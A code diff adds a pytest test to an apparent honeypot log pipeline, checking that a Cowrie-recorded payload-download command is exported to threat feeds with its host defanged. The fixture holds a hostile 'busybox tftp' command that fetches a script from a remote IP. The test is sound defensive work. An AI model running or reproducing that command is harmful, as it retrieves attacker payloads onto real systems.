@@ -68,3 +68,18 @@ def test_new_york_joins_existing_feed_with_sensor_scoped_sessions(tmp_path):
     export(state, TARGET, tmp_path / "feeds")
     feed = (tmp_path / "feeds/high-confidence-ips-7d.txt").read_text()
     assert feed.splitlines().count(address) == 1
+
+
+def test_payload_exports_keep_tftp_host_defanged(tmp_path):
+    emit(tmp_path, NY_SSH, TARGET, [{
+        "eventid": "cowrie.command.input", "timestamp": f"{TARGET}T01:00:00Z",
+        "src_ip": "45.142.212.21", "session": "tftp-test",
+        "input": "busybox tftp -g -r tftp.sh 103.153.68.126",
+    }])
+    state = empty_state()
+    extract(TARGET, tmp_path, state)
+    export(state, TARGET, tmp_path / "feeds")
+    for suffix in ("json", "csv"):
+        feed = (tmp_path / "feeds" / f"payload-delivery-7d.{suffix}").read_text()
+        assert "tftp://103.153.68[.]126/tftp.sh" in feed
+        assert "tftp://103.153.68.126" not in feed
